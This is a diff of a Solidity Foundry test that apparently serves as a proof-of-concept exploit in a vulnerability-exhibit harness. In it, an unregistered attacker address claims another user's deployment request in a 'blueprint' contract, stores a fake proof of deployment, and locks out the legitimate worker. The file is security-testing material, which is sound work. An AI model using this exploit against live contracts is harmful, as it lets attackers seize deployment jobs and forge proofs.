@@ -2,61 +2,57 @@
 pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
-import "../MockERC721.sol";
 
 contract Exploit_149_L12_r1 is ExhibitHarness {
-    function _setupNFT(address attacker) private returns (MockERC721 nft) {
-        nft = new MockERC721();
-        blueprint.setNFTContractAddress(address(nft));
-        nft.mint(attacker, 1);
-        nft.mint(attacker, 2);
-    }
-
-    function _createAgentRequest(address attacker, bytes32 projectId, uint256 tokenId)
-        private
-        returns (bytes32)
-    {
-        vm.prank(attacker);
-        return blueprint.createAgentWithNFT(projectId, "proposal", address(0), "server", tokenId);
-    }
-
-    function _workerSubmit(address worker, bytes32 projectId, bytes32 requestId) private returns (bool) {
-        bytes memory data =
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projectId, requestId);
-        vm.prank(worker);
-        return _probe("workerSubmitDeploymentRequest", address(blueprint), data);
-    }
-
-    function _attackerSubmit(address attacker, bytes32 projectId, bytes32 requestId) private returns (bool) {
-        bytes memory data =
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projectId, requestId);
-        vm.prank(attacker);
-        return _bypass("unregisteredWorkerSubmitsDeploymentRequest", address(blueprint), data);
-    }
+    address constant WORKER = address(0xB0B);
+    address constant ATTACKER = address(0xBAD);
+    address constant USER = address(0xCAFE);
+    bytes32 constant PROJ1 = keccak256("proj1");
+    bytes32 constant PROJ2 = keccak256("proj2");
+    string constant BASE64 = "eyJ0eXBlIjoiREEifQ==";
+    string constant SERVER = "https://app.crestal.network";
 
     function exploit() internal override {
-        address attacker = address(0xA77AC);
-        address worker = workerAddress;
-
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
 
-        _setupNFT(attacker);
+        _victim(WORKER);
+        _attacker(ATTACKER);
+        _protocol(address(blueprint));
 
-        vm.prank(worker);
+        vm.prank(WORKER);
         blueprint.setWorkerPublicKey(hex"1234");
 
-        bytes32 projectA = bytes32(uint256(0x1111));
-        bytes32 reqA = _createAgentRequest(attacker, projectA, 1);
-        assertTrue(_workerSubmit(worker, projectA, reqA), "worker should claim fresh request before attack");
+        vm.startPrank(USER);
+        bytes32 req1 = blueprint.createProjectIDAndDeploymentRequest(PROJ1, BASE64, SERVER);
+        bytes32 req2 = blueprint.createProjectIDAndDeploymentRequest(PROJ2, BASE64, SERVER);
+        vm.stopPrank();
 
-        bytes32 projectB = bytes32(uint256(0x2222));
-        bytes32 reqB = _createAgentRequest(attacker, projectB, 2);
+        vm.prank(WORKER);
+        bool okBefore = _probe(
+            "workerClaim",
+            address(blueprint),
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", PROJ1, req1)
+        );
+        assertTrue(okBefore, "worker claim before failed");
 
-        assertTrue(_attackerSubmit(attacker, projectB, reqB), "unregistered attacker should not submit");
-        (, address assigned) = blueprint.requestDeploymentStatus(reqB);
-        assertEq(assigned, attacker, "attacker should steal worker assignment");
+        vm.prank(ATTACKER);
+        bool claimed = blueprint.submitDeploymentRequest(PROJ2, req2);
+        assertTrue(claimed, "attacker claim failed");
 
-        assertFalse(_workerSubmit(worker, projectB, reqB), "legitimate worker should be blocked");
+        vm.prank(ATTACKER);
+        blueprint.submitProofOfDeployment(PROJ2, req2, "fake-proof");
+        assertEq(blueprint.getDeploymentProof(req2), "fake-proof", "fake proof not stored");
+
+        (, address assigned) = blueprint.requestDeploymentStatus(req2);
+        assertEq(assigned, ATTACKER, "attacker not assigned");
+
+        vm.prank(WORKER);
+        bool okAfter = _probe(
+            "workerClaim",
+            address(blueprint),
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", PROJ2, req2)
+        );
+        assertFalse(okAfter, "worker claim after should revert");
     }
 }
